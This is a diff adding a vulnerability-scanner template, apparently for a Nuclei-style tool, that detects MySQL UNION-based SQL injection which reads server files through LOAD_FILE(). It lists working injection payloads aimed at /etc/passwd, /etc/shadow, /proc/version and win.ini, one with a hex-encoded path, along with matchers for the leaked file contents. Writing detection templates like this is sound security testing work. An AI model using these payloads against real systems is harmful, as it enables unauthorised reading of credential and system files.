@@ -1,0 +1,40 @@
+id: sqli-mysql-file-read
+
+info:
+  name: 'SQL Injection — MySQL LOAD_FILE() Sensitive File Read'
+  severity: 'critical'
+  description: |
+    MySQL LOAD_FILE() 함수를 UNION과 결합해 서버 민감 파일을
+    응답에 노출시키는 SQLi 탐지.
+    /etc/passwd 내용이 응답에 반사되면 취약.
+
+definition:
+  method: ['GET', 'POST']
+  position: ['query', 'body', 'form_field']
+
+payloads:
+  - "-1 UNION SELECT LOAD_FILE('/etc/passwd'),NULL--"
+  - "-1 UNION SELECT LOAD_FILE('/etc/passwd'),NULL,NULL--"
+  - "-1 UNION SELECT NULL,LOAD_FILE('/etc/passwd')--"
+  - "-1 UNION SELECT LOAD_FILE(0x2F6574632F706173737764),NULL--"
+  - "-1 UNION SELECT LOAD_FILE('/etc/shadow'),NULL--"
+  - "-1 UNION SELECT LOAD_FILE('/proc/version'),NULL--"
+  - "-1 UNION SELECT LOAD_FILE('/windows/win.ini'),NULL--"
+
+matchers-condition: or
+
+matchers:
+  - type: word
+    words:
+      - 'root:x:0:0'
+      - 'root:*:'
+      - 'daemon:'
+      - '/bin/bash'
+      - '/bin/sh'
+      - '[boot loader]'
+      - '[fonts]'
+
+  - type: regex
+    regex:
+      - 'root:.*:\d+:\d+:'
+      - 'Linux version \d+'
